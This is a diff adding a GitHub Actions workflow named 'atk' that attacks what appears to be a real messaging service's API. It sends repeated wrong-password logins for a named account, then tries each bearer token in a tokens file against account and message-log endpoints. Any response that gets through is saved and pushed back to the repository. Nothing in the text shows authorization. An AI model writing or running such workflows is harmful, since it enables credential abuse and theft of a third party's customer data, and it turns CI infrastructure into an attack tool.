@@ -1,0 +1,36 @@
+name: atk
+on: workflow_dispatch
+jobs:
+  atk:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - name: run
+        run: |
+          mkdir -p out
+          echo "== rate limit test ==" > out/summary.txt
+          for i in $(seq 1 20); do
+            c=$(curl -sk -o /tmp/o -w "%{http_code}" -X POST -H 'Content-Type: application/json' -d "{\"username\":\"gcbank-smpp\",\"password\":\"wrong$i\"}" https://elastic.messangi.me/kingslanding/login)
+            echo -n "$c " >> out/summary.txt
+          done
+          echo >> out/summary.txt
+          echo "== token test ==" >> out/summary.txt
+          n=0
+          while read -r t; do
+            [ -z "$t" ] && continue
+            n=$((n+1))
+            for ep in "kingslanding/v2/myself" "missandei/v2/mlog?limit=3" "missandei/v3/mlog?from=2026-12-01&to=2026-12-20&channel=S&limit=3"; do
+              c=$(curl -sk -o /tmp/o -w "%{http_code}" -H "Authorization: Bearer $t" "https://elastic.messangi.me/$ep")
+              echo "$n $ep -> $c" >> out/summary.txt
+              if [ "$c" != "401" ] && [ "$c" != "403" ]; then
+                cp /tmp/o "out/hit_${n}_$(echo $ep | tr '/?=&' '____').txt"
+              fi
+            done
+          done < tokens.txt
+          echo "done tokens=$n" >> out/summary.txt
+      - name: commit
+        run: |
+          git config user.email a@b.c; git config user.name a
+          git add out || true
+          git commit -m results || true
+          git push || true
